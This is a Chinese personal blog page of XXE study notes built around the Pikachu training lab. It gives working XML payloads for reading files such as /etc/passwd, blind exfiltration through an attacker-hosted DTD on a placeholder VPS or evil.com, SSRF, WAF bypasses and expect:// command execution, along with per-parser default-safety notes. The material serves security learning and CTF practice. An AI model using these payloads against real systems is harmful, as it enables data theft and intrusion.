@@ -1,0 +1,1356 @@
+
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="utf-8" />
+    <title>XXE XML 外部实体 | lgb的小站</title>
+    <meta name="author" content="lgb" />
+    <meta name="description" content="当我猜到谜底，才发现 一切都已过去，岁月已换了谜底 ——席慕容《谜题》" />
+    <meta name="keywords" content="" />
+    <meta
+        name="viewport"
+        content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0"
+    />
+    <link rel="icon" href="/images/avatar.jpg" />
+    <link rel="preconnect" href="https://s4.zstatic.net" />
+<script src="https://s4.zstatic.net/ajax/libs/vue/3.3.7/vue.global.prod.min.js"></script>
+<link rel="stylesheet" href="https://s4.zstatic.net/ajax/libs/font-awesome/6.4.2/css/all.min.css" />
+<link rel="preconnect" href="https://fonts.googleapis.cn" />
+<link rel="preconnect" href="https://fonts.gstatic.cn" crossorigin />
+<link
+    rel="stylesheet"
+    href="https://fonts.googleapis.cn/css2?family=Fira+Code:wght@400;500;600;700&family=Lexend:wght@400;500;600;700;800;900&family=Noto+Sans+SC:wght@400;500;600;700;800;900&display=swap"
+/>
+<script> const mixins = {}; </script>
+
+<script src="https://polyfill.alicdn.com/v3/polyfill.min.js?features=default"></script>
+
+
+<script src="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://s4.zstatic.net/ajax/libs/highlightjs-line-numbers.js/2.8.0/highlightjs-line-numbers.min.js"></script>
+<link
+    rel="stylesheet"
+    href="https://s4.zstatic.net/ajax/libs/highlight.js/11.9.0/styles/github.min.css"
+/>
+<script src="/js/lib/highlight.js"></script>
+
+
+
+<script src="/js/lib/preview.js"></script>
+
+
+
+
+
+
+
+
+
+<link rel="stylesheet" href="/css/main.css" />
+<link rel="stylesheet" href="/css/boards.css" />
+
+<meta name="generator" content="Hexo 8.1.2"></head>
+<body>
+    <div id="layout">
+        <transition name="fade">
+            <div id="loading" v-show="loading">
+                <div id="loading-circle">
+                    <h2>LOADING</h2>
+                    <p>加载过慢请开启缓存 浏览器默认开启</p>
+                    <img src="/images/loading.gif" />
+                </div>
+            </div>
+        </transition>
+        <div id="menu" :class="{ hidden: hiddenMenu, 'menu-color': menuColor}">
+    <nav id="desktop-menu">
+        <a class="title" href="/">
+            <span>LGB的小站</span>
+        </a>
+        
+        <a href="/">
+            <i class="fa-solid fa-house fa-fw"></i>
+            <span>&ensp;Home</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/notes/">
+            <i class="fa-solid fa-layer-group fa-fw"></i>
+            <span>&ensp;板块</span>
+        </a>
+        
+        <a href="/about">
+            <i class="fa-solid fa-id-card fa-fw"></i>
+            <span>&ensp;About</span>
+        </a>
+        
+        <a href="/archives">
+            <i class="fa-solid fa-box-archive fa-fw"></i>
+            <span>&ensp;Archives</span>
+        </a>
+        
+        <a href="/categories">
+            <i class="fa-solid fa-bookmark fa-fw"></i>
+            <span>&ensp;Categories</span>
+        </a>
+        
+        <a href="/tags">
+            <i class="fa-solid fa-tags fa-fw"></i>
+            <span>&ensp;Tags</span>
+        </a>
+        
+        <a href="/links">
+            <i class="fa-solid fa-link fa-fw"></i>
+            <span>&ensp;Links</span>
+        </a>
+        
+        <a href="/game">
+            <i class="fa-solid fa-gamepad fa-fw"></i>
+            <span>&ensp;Game</span>
+        </a>
+        
+    </nav>
+    <nav id="mobile-menu">
+        <div class="title" @click="showMenuItems = !showMenuItems">
+            <i class="fa-solid fa-bars fa-fw"></i>
+            <span>&emsp;LGB的小站</span>
+        </div>
+        <transition name="slide">
+            <div class="items" v-show="showMenuItems">
+                
+                <a href="/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-house fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Home</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/notes/">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-layer-group fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">板块</div>
+                    </div>
+                </a>
+                
+                <a href="/about">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-id-card fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">About</div>
+                    </div>
+                </a>
+                
+                <a href="/archives">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-box-archive fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Archives</div>
+                    </div>
+                </a>
+                
+                <a href="/categories">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-bookmark fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Categories</div>
+                    </div>
+                </a>
+                
+                <a href="/tags">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-tags fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Tags</div>
+                    </div>
+                </a>
+                
+                <a href="/links">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-link fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Links</div>
+                    </div>
+                </a>
+                
+                <a href="/game">
+                    <div class="item">
+                        <div style="min-width: 20px; max-width: 50px; width: 10%">
+                            <i class="fa-solid fa-gamepad fa-fw"></i>
+                        </div>
+                        <div style="min-width: 100px; max-width: 150%; width: 20%">Game</div>
+                    </div>
+                </a>
+                
+            </div>
+        </transition>
+    </nav>
+</div>
+<transition name="fade">
+    <div id="menu-curtain" @click="showMenuItems = !showMenuItems" v-show="showMenuItems"></div>
+</transition>
+
+        <div id="main" :class="loading ? 'into-enter-from': 'into-enter-active'">
+<div class="article">
+<div class="board-detail" v-pre>
+    <div class="board-crumb"><a href="/">Home</a> &nbsp;/&nbsp; <a href="/notes/">板块</a> &nbsp;/&nbsp; <span>XXE XML 外部实体</span></div>
+    <h1 class="board-h1">XXE XML 外部实体</h1>
+    <div class="board-meta">XML External Entity Injection &nbsp;·&nbsp; 2 篇资料 &nbsp;·&nbsp; 10 个主题</div>
+    <p class="board-intro">DTD 与实体基础打底，有回显 / 无回显 / 基于错误 / XInclude 四类攻击，覆盖 SVG、DOCX、SOAP、RSS 场景与参数实体、UTF-7 等绕过。</p>
+    <div class="board-topics">
+        <span class="board-chip">XML 文档结构与 DTD</span>
+        <span class="board-chip">普通实体 vs 参数实体</span>
+        <span class="board-chip">有回显 XXE</span>
+        <span class="board-chip">无回显 XXE / 外带</span>
+        <span class="board-chip">基于错误与 CDATA 突破</span>
+        <span class="board-chip">XInclude / SVG / DOCX / SOAP</span>
+        <span class="board-chip">Billion Laughs</span>
+        <span class="board-chip">expect:// RCE</span>
+        <span class="board-chip">参数实体绕过 WAF</span>
+        <span class="board-chip">XXE → SSRF</span>
+    </div>
+    <div class="board-toc"><h3>本板块目录</h3><ul>
+        <li><a href="#src-0">XXE 知识点总结 + Pikachu 靶场</a> <span class="board-count">源码分析、预设 payload、攻击分类、CTF 场景、快速参考卡片</span></li>
+        <li><a href="#src-1">XXE 知识体系总结</a> <span class="board-count">实体编码技巧、各语言现状、过滤绕过表、协议速查、通用 payload</span></li>
+    </ul></div>
+    <div class="board-sources">
+        <section id="src-0">
+            <h2 class="board-src-title">XXE 知识点总结 + Pikachu 靶场</h2>
+            <p class="board-src-note">源码分析、预设 payload、攻击分类、CTF 场景、快速参考卡片</p>
+            <div class="content md-body">
+<h1>XXE (XML External Entity Injection) 知识点总结</h1>
+<h2>一、什么是 XXE</h2>
+<p>XXE 全称 XML External Entity Injection，即 <strong>XML 外部实体注入漏洞</strong>。</p>
+<p>攻击者通过向服务器注入恶意的 XML 实体内容，让服务器按照攻击者指定的配置去解析执行，导致：
+- 任意文件读取
+- SSRF（服务端请求伪造）
+- 拒绝服务（DoS）
+- 远程代码执行（RCE，极少见）</p>
+<p>数据流：<strong>攻击者 → 发送恶意 XML → 服务器解析 → 触发漏洞</strong></p>
+<hr />
+<h2>二、XML 基础知识</h2>
+<h3>2.1 XML 文档结构</h3>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;   &lt;!-- XML 声明 --&gt;
+&lt;!DOCTYPE root [                           &lt;!-- DTD 文档类型定义 --&gt;
+  &lt;!ENTITY name &quot;value&quot;&gt;                   &lt;!-- 内部实体 --&gt;
+  &lt;!ENTITY ext SYSTEM &quot;URI&quot;&gt;               &lt;!-- 外部实体 --&gt;
+]&gt;
+&lt;root&gt;&amp;name;&lt;/root&gt;                        &lt;!-- 文档元素 --&gt;
+</code></pre>
+<h3>2.2 实体分类</h3>
+<table>
+<thead>
+<tr>
+<th>类型</th>
+<th>定义</th>
+<th>示例</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>内部实体</td>
+<td>值在 DTD 内部定义</td>
+<td><code>&lt;!ENTITY x "hello"&gt;</code></td>
+</tr>
+<tr>
+<td>外部实体</td>
+<td>值从外部 URI 加载</td>
+<td><code>&lt;!ENTITY x SYSTEM "file:///etc/passwd"&gt;</code></td>
+</tr>
+<tr>
+<td>参数实体</td>
+<td>仅在 DTD 内使用，用 <code>%</code> 引用</td>
+<td><code>&lt;!ENTITY % x SYSTEM "http://evil.dtd"&gt;</code></td>
+</tr>
+<tr>
+<td>通用实体</td>
+<td>在 XML 文档中使用，用 <code>&amp;</code> 引用</td>
+<td><code>&lt;root&gt;&amp;x;&lt;/root&gt;</code></td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2>三、Pikachu 靶场 XXE 详解</h2>
+<h3>3.1 源码分析（<code>xxe_1.php</code>）</h3>
+<pre><code class="language-php">$xml = $_POST['xml'];  // 直接接收用户输入的 XML
+// LIBXML_NOENT 手动开启了外部实体解析！
+$data = @simplexml_load_string($xml, 'SimpleXMLElement', LIBXML_NOENT);
+if ($data) {
+    $html .= &quot;&lt;pre&gt;{$data}&lt;/pre&gt;&quot;;  // 回显解析结果
+}
+</code></pre>
+<p><strong>漏洞关键点：<code>LIBXML_NOENT</code></strong></p>
+<ul>
+<li>PHP 的 libxml ≥ 2.9.0 版本<strong>默认禁用</strong>外部实体解析</li>
+<li>但代码手动加了 <code>LIBXML_NOENT</code> 选项，<strong>强制开启</strong>实体替换</li>
+<li>这就是靶场为了模拟漏洞故意为之</li>
+</ul>
+<h3>3.2 靶场预设 Payload</h3>
+<p>源码中直接给出了两个 payload：</p>
+<p><strong>读文件 paylaod：</strong></p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE ANY [
+    &lt;!ENTITY f SYSTEM &quot;file:///etc/passwd&quot;&gt;
+]&gt;
+&lt;x&gt;&amp;f;&lt;/x&gt;
+</code></pre>
+<p><strong>测试 payload：</strong></p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE note [
+    &lt;!ENTITY hacker &quot;ESHLkangi&quot;&gt;
+]&gt;
+&lt;name&gt;&amp;hacker;&lt;/name&gt;
+</code></pre>
+<h3>3.3 攻击步骤</h3>
+<ol>
+<li>打开 <code>http://localhost:8081/vul/xxe/xxe_1.php</code></li>
+<li>在输入框中粘贴读文件 payload</li>
+<li>点击提交</li>
+<li>页面回显 <code>/etc/passwd</code> 内容</li>
+</ol>
+<h3>3.4 实战演练 Payload</h3>
+<p><strong>读取 PHP 源码（用 php://filter 绕过长文本）：</strong></p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE ANY [
+    &lt;!ENTITY f SYSTEM &quot;php://filter/read=convert.base64-encode/resource=/var/www/html/inc/config.inc.php&quot;&gt;
+]&gt;
+&lt;x&gt;&amp;f;&lt;/x&gt;
+</code></pre>
+<p><strong>内网探测（SSRF）：</strong></p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE ANY [
+    &lt;!ENTITY f SYSTEM &quot;http://127.0.0.1:3306&quot;&gt;
+]&gt;
+&lt;x&gt;&amp;f;&lt;/x&gt;
+</code></pre>
+<hr />
+<h2>四、XXE 攻击手法全分类</h2>
+<h3>4.1 有回显 XXE</h3>
+<p>最常见的场景，服务器解析 XML 后直接返回实体内容。</p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+    &lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;
+]&gt;
+&lt;root&gt;&amp;xxe;&lt;/root&gt;
+</code></pre>
+<h3>4.2 无回显 XXE（Blind XXE）</h3>
+<p>服务器解析 XML 但<strong>不返回结果</strong>。需要通过带外通道（OOB）窃取数据。</p>
+<p><strong>带外数据外带（Out-of-Band）：</strong></p>
+<p>步骤1 — 在自己的 VPS 上放置恶意 DTD 文件（<code>evil.dtd</code>）：</p>
+<pre><code class="language-xml">&lt;!ENTITY % file SYSTEM &quot;php://filter/read=convert.base64-encode/resource=/etc/passwd&quot;&gt;
+&lt;!ENTITY % eval &quot;&lt;!ENTITY &amp;#x25; exfil SYSTEM 'http://YOUR_VPS/%file;'&gt;&quot;&gt;
+%eval;
+%exfil;
+</code></pre>
+<p>步骤2 — 向目标发送 payload：</p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+    &lt;!ENTITY % xxe SYSTEM &quot;http://YOUR_VPS/evil.dtd&quot;&gt;
+]&gt;
+&lt;root&gt;test&lt;/root&gt;
+</code></pre>
+<p>步骤3 — VPS 的 web 日志中收到 base64 编码的 <code>/etc/passwd</code>。</p>
+<h3>4.3 错误回显 XXE</h3>
+<p>利用报错信息泄露数据。</p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+    &lt;!ENTITY % file SYSTEM &quot;file:///etc/passwd&quot;&gt;
+    &lt;!ENTITY % eval &quot;&lt;!ENTITY &amp;#x25; error SYSTEM 'file:///nonexistent/%file;'&gt;&quot;&gt;
+    %eval;
+    %error;
+]&gt;
+&lt;root&gt;test&lt;/root&gt;
+</code></pre>
+<p>报错信息会显示 <code>/etc/passwd</code> 的内容。</p>
+<h3>4.4 CDATA 突破</h3>
+<p>当目标回显限制特殊字符时，用 CDATA 包裹读取的内容。</p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+    &lt;!ENTITY % start &quot;&lt;![CDATA[&quot;&gt;
+    &lt;!ENTITY % file SYSTEM &quot;file:///etc/passwd&quot;&gt;
+    &lt;!ENTITY % end &quot;]]&gt;&quot;&gt;
+    &lt;!ENTITY % dtd SYSTEM &quot;http://YOUR_VPS/cdata.dtd&quot;&gt;
+    %dtd;
+]&gt;
+&lt;root&gt;&amp;all;&lt;/root&gt;
+</code></pre>
+<p><code>cdata.dtd</code>：</p>
+<pre><code class="language-xml">&lt;!ENTITY all &quot;%start;%file;%end;&quot;&gt;
+</code></pre>
+<hr />
+<h2>五、CTF 常见 XXE 场景</h2>
+<h3>5.1 JSON/XML 切换绕过</h3>
+<p>CTF 中常见<strong>参数可控但默认传 JSON</strong>。改成 XML 格式并注入。</p>
+<pre><code>原始请求（JSON）：
+POST /api HTTP/1.1
+Content-Type: application/json
+
+{&quot;name&quot;: &quot;admin&quot;}
+
+修改为（XML）：
+POST /api HTTP/1.1
+Content-Type: application/xml
+
+&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+    &lt;!ENTITY xxe SYSTEM &quot;file:///flag&quot;&gt;
+]&gt;
+&lt;name&gt;&amp;xxe;&lt;/name&gt;
+</code></pre>
+<p><strong>关键：修改 <code>Content-Type</code> 从 <code>application/json</code> 到 <code>application/xml</code></strong></p>
+<h3>5.2 SVG 文件上传 XXE</h3>
+<p>CTF 中常见<strong>头像上传功能</strong>，允许传 SVG。</p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+    &lt;!ENTITY xxe SYSTEM &quot;file:///flag&quot;&gt;
+]&gt;
+&lt;svg xmlns=&quot;http://www.w3.org/2000/svg&quot;&gt;
+    &lt;text x=&quot;0&quot; y=&quot;50&quot; font-size=&quot;50&quot;&gt;&amp;xxe;&lt;/text&gt;
+&lt;/svg&gt;
+</code></pre>
+<p>上传后下载/查看头像 SVG，图片中显示 flag。</p>
+<h3>5.3 DOCX/XLSX 文件 XXE</h3>
+<p>Office 文档（.docx/.xlsx）本质是 ZIP，内部包含 XML 文件。解压 → 在 <code>word/document.xml</code> 注入 XXE → 重新打包上传。</p>
+<h3>5.4 SOAP API XXE</h3>
+<p>SOAP 接口默认 XML 格式，直接注入即可。</p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+    &lt;!ENTITY xxe SYSTEM &quot;file:///flag&quot;&gt;
+]&gt;
+&lt;soap:Envelope xmlns:soap=&quot;http://schemas.xmlsoap.org/soap/envelope/&quot;&gt;
+    &lt;soap:Body&gt;
+        &lt;foo&gt;&amp;xxe;&lt;/foo&gt;
+    &lt;/soap:Body&gt;
+&lt;/soap:Envelope&gt;
+</code></pre>
+<h3>5.5 RSS/Atom 订阅 XXE</h3>
+<p>RSS 阅读器通常使用 XML，可以注入实体。</p>
+<h3>5.6 XInclude 绕过</h3>
+<p>当无法控制 <code>&lt;!DOCTYPE&gt;</code> 时，使用 <code>XInclude</code>。</p>
+<pre><code class="language-xml">&lt;root xmlns:xi=&quot;http://www.w3.org/2001/XInclude&quot;&gt;
+    &lt;xi:include parse=&quot;text&quot; href=&quot;file:///flag&quot;/&gt;
+&lt;/root&gt;
+</code></pre>
+<h3>5.7 参数实体绕过 WAF</h3>
+<p>WAF 通常检测 <code>&lt;!ENTITY</code> 外部实体，但可以先用参数实体加载远程 DTD 绕过。</p>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+    &lt;!ENTITY % xxe SYSTEM &quot;http://YOUR_VPS/evil.dtd&quot;&gt;
+    %xxe;
+]&gt;
+&lt;root&gt;test&lt;/root&gt;
+</code></pre>
+<h3>5.8 UTF-7 编码绕过</h3>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-7&quot;?&gt;
++ADwAIQ-DOCTYPE foo+AFs-
++ADwAIQ-ENTITY xxe SYSTEM &quot;file:///flag&quot;+AD4-
++AF0-
++ADw-root+AD4AJg-xxe+ADsAPA-/root+AD4-
+</code></pre>
+<h3>5.9 XXE → SSRF → 内网攻击</h3>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+    &lt;!ENTITY xxe SYSTEM &quot;http://192.168.1.1:8080/admin&quot;&gt;
+]&gt;
+&lt;root&gt;&amp;xxe;&lt;/root&gt;
+</code></pre>
+<p>通过 XXE 访问内网资产，配合 <code>expect://</code> 协议（PHP）甚至能 RCE：</p>
+<pre><code class="language-xml">&lt;!ENTITY xxe SYSTEM &quot;expect://id&quot;&gt;
+</code></pre>
+<hr />
+<h2>六、各语言/框架 XXE 现状</h2>
+<table>
+<thead>
+<tr>
+<th>语言/库</th>
+<th>默认是否安全</th>
+<th>备注</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>PHP (libxml ≥ 2.9.0)</td>
+<td>安全</td>
+<td>需手动加 <code>LIBXML_NOENT</code> 才可攻击</td>
+</tr>
+<tr>
+<td>Java (SAXParser)</td>
+<td><strong>不安全</strong></td>
+<td>需手动 <code>setFeature</code> 关闭</td>
+</tr>
+<tr>
+<td>Java (DocumentBuilder)</td>
+<td><strong>不安全</strong></td>
+<td>需手动配置 <code>setExpandEntityReferences(false)</code></td>
+</tr>
+<tr>
+<td>.NET (XmlReader)</td>
+<td>安全</td>
+<td><code>XmlResolver = null</code> 默认</td>
+</tr>
+<tr>
+<td>Python (lxml)</td>
+<td>安全</td>
+<td><code>resolve_entities=False</code> 默认</td>
+</tr>
+<tr>
+<td>Python (xml.etree)</td>
+<td>安全</td>
+<td>默认不解析外部实体</td>
+</tr>
+<tr>
+<td>Go (encoding/xml)</td>
+<td>安全</td>
+<td>不处理 DTD</td>
+</tr>
+</tbody>
+</table>
+<h2>七、快速参考卡片</h2>
+<pre><code>┌──────────────────────────────────────────────────────────┐
+│                    XXE 攻击速查表                          │
+├──────────────────────────────────────────────────────────┤
+│  有回显：                                                  │
+│    &lt;!ENTITY x SYSTEM &quot;file:///flag&quot;&gt;  +  &lt;root&gt;&amp;x;&lt;/root&gt; │
+│                                                          │
+│  读 PHP 源码：                                             │
+│    &lt;!ENTITY x SYSTEM &quot;php://filter/.../resource=xx.php&quot;&gt;  │
+│                                                          │
+│  无回显（Blind OOB）：                                      │
+│    远程 DTD + 参数实体 + VPS 监听                           │
+│                                                          │
+│  绕过技巧：                                                │
+│    JSON → XML Content-Type 切换                           │
+│    SVG 文件上传                                           │
+│    XInclude 绕过 DOCTYPE 限制                              │
+│    UTF-7 编码                                            │
+│                                                          │
+│  关键协议：                                                │
+│    file://   expect://   php://filter                     │
+│    http://   ftp://      gopher://                        │
+│    jar://(Java)  netdoc://(Java)                         │
+└──────────────────────────────────────────────────────────┘
+</code></pre>
+            </div>
+        </section>
+        <section id="src-1">
+            <h2 class="board-src-title">XXE 知识体系总结</h2>
+            <p class="board-src-note">实体编码技巧、各语言现状、过滤绕过表、协议速查、通用 payload</p>
+            <div class="content md-body">
+<h1>XXE (XML External Entity Injection) 知识体系总结</h1>
+<p>XXE（XML 外部实体注入）是指攻击者利用 XML 解析器对外部实体的处理，构造恶意 XML 实现<strong>文件读取、SSRF、内网探测</strong>甚至<strong>==RCE==</strong>的安全漏洞。</p>
+<hr />
+<h2>一、XML 基础</h2>
+<h3>1.1 XML 文档结构</h3>
+<p>一个完整的 XML 文档包含三部分：</p>
+<pre><code>XML声明 → DTD（可选） → 文档元素（根元素）
+</code></pre>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot; encoding=&quot;UTF-8&quot;?&gt;   &lt;!-- XML 声明 --&gt;
+&lt;!DOCTYPE foo [                            &lt;!-- DTD 文档类型定义 --&gt;
+  &lt;!ELEMENT foo ANY&gt;
+  &lt;!ENTITY xxe &quot;test&quot;&gt;
+]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;                           &lt;!-- 文档元素 --&gt;
+</code></pre>
+<h3>1.2 DTD（Document Type Definition）</h3>
+<p><strong>==DTD 的作用==</strong>：定义 XML 文档的结构、合法元素、属性，以及<strong>实体</strong>。</p>
+<p><strong>DTD 声明方式</strong>：</p>
+<table>
+<thead>
+<tr>
+<th>方式</th>
+<th>语法</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>内部 DTD</td>
+<td><code>&lt;!DOCTYPE 根元素 [ ... ]&gt;</code></td>
+<td>写在 XML 文档内部</td>
+</tr>
+<tr>
+<td>外部 DTD</td>
+<td><code>&lt;!DOCTYPE 根元素 SYSTEM "xxx.dtd"&gt;</code></td>
+<td>引用外部 .dtd 文件</td>
+</tr>
+</tbody>
+</table>
+<h3>1.3 实体（Entity）分类</h3>
+<table>
+<thead>
+<tr>
+<th>类型</th>
+<th>语法</th>
+<th>说明</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>内部通用实体</td>
+<td><code>&lt;!ENTITY name "value"&gt;</code></td>
+<td>在 DTD 中定义，XML 中用 <code>&amp;name;</code> 引用</td>
+</tr>
+<tr>
+<td>外部通用实体</td>
+<td><code>&lt;!ENTITY name SYSTEM "URI"&gt;</code></td>
+<td>引用外部资源（<strong>==XXE 核心==</strong>）</td>
+</tr>
+<tr>
+<td>参数实体</td>
+<td><code>&lt;!ENTITY % name "value"&gt;</code></td>
+<td><strong>==只能在 DTD 内部使用==</strong>，用 <code>%name;</code> 引用</td>
+</tr>
+<tr>
+<td>外部参数实体</td>
+<td><code>&lt;!ENTITY % name SYSTEM "URI"&gt;</code></td>
+<td>引用外部 DTD 中的参数实体</td>
+</tr>
+<tr>
+<td>字符实体</td>
+<td><code>&amp;#60;</code> <code>&amp;#x3c;</code></td>
+<td>十进制/十六进制字符引用</td>
+</tr>
+<tr>
+<td>预定义实体</td>
+<td><code>&amp;lt;</code> <code>&amp;gt;</code> <code>&amp;amp;</code> <code>&amp;quot;</code> <code>&amp;apos;</code></td>
+<td>XML 内置的 5 个</td>
+</tr>
+</tbody>
+</table>
+<h3>1.4 关键区别：普通实体 vs 参数实体</h3>
+<pre><code>普通实体 &amp;xxe;    → 只能在 XML 文档内容中使用
+参数实体 %xxe;    → 只能在 DTD 内部使用
+</code></pre>
+<pre><code class="language-xml">&lt;!-- 普通实体：在 XML 内容中使用 &amp; 引用 --&gt;
+&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe &quot;hello&quot;&gt;
+]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;     &lt;!-- 这里用 &amp; --&gt;
+
+&lt;!-- 参数实体：在 DTD 内部使用 % 引用 --&gt;
+&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY % param &quot;world&quot;&gt;
+  &lt;!ENTITY xxe &quot;hello %param;&quot;&gt;   &lt;!-- 这里用 % --&gt;
+]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;
+</code></pre>
+<h3>1.5 参数实体中的编码技巧</h3>
+<p>在 DTD 中构造嵌套实体时，<code>%</code> 会被解析为参数实体开始标记。用 <code>&amp;#x25;</code> 代替字面 <code>%</code>：</p>
+<pre><code class="language-xml">&lt;!-- 错误写法：%file; 会被误认为参数实体 --&gt;
+&lt;!ENTITY % start &quot;&lt;!ENTITY send SYSTEM 'http://evil.com/?d=%file;'&gt;&quot;&gt;
+
+&lt;!-- 正确写法：用 &amp;#x25; 编码 % --&gt;
+&lt;!ENTITY % start &quot;&lt;!ENTITY &amp;#x25; send SYSTEM 'http://evil.com/?d=%file;'&gt;&quot;&gt;
+</code></pre>
+<hr />
+<h2>二、XXE 漏洞概述</h2>
+<h3>2.1 漏洞定义</h3>
+<p>攻击者利用 XML 解析器对外部实体的处理，构造恶意 XML，实现<strong>==文件读取、SSRF、DoS==</strong>甚至<strong>==RCE==</strong>。</p>
+<h3>2.2 漏洞成因（数据流）</h3>
+<pre><code>用户可控的 XML 数据
+        ↓
+  服务端 XML 解析器
+        ↓
+  开启了外部实体解析（默认或手动）
+        ↓
+  外部实体被解析执行（file:// http:// 等协议）
+        ↓
+  结果返回给攻击者或外带到攻击者服务器
+</code></pre>
+<p><strong>三个关键条件</strong>：</p>
+<ol>
+<li>服务端接收并解析用户提交的 XML</li>
+<li>XML 解析器<strong>启用了外部实体解析</strong></li>
+<li>解析结果能回显（或能触发出站请求做 Blind XXE）</li>
+</ol>
+<h3>2.3 常见功能入口</h3>
+<table>
+<thead>
+<tr>
+<th>功能</th>
+<th>XXE 场景</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>SOAP API / WebService</td>
+<td>XML 格式请求</td>
+</tr>
+<tr>
+<td>文件上传（SVG、DOCX、XLSX）</td>
+<td>元数据 XML 解析</td>
+</tr>
+<tr>
+<td>支付回调 / 第三方接口</td>
+<td>XML 格式数据</td>
+</tr>
+<tr>
+<td>SSO / SAML 认证</td>
+<td>SAML 文档解析</td>
+</tr>
+<tr>
+<td>RSS 阅读器</td>
+<td>RSS 订阅解析</td>
+</tr>
+<tr>
+<td>UBB/富文本编辑器</td>
+<td>HTML→XML 处理</td>
+</tr>
+<tr>
+<td>系统配置导入</td>
+<td>XML 配置文件导入</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2>三、XXE 攻击类型</h2>
+<h3>3.1 有回显 XXE</h3>
+<h4>基础实体注入（最小验证）</h4>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe &quot;test123&quot;&gt;
+]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;
+</code></pre>
+<p>回显 <code>test123</code> → XXE 存在。</p>
+<h4>文件读取（file:// 协议）</h4>
+<pre><code class="language-xml">&lt;?xml version=&quot;1.0&quot;?&gt;
+&lt;!DOCTYPE foo [
+  &lt;!ENTITY xxe SYSTEM &quot;file:///etc/passwd&quot;&gt;
+]&gt;
+&lt;foo&gt;&amp;xxe;&lt;/foo&gt;
+</code></pre>
+<p>常用目标文件：</p>
+<table>
+<thead>
+<tr>
+<th>文件路径</th>
+<th>内容</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>/etc/passwd</code></td>
+<td>系统用户列表</td>
+</tr>
+<tr>
+<td><code>/etc/hosts</code></td>
+<td>内网主机名</td>
+</tr>
+<tr>
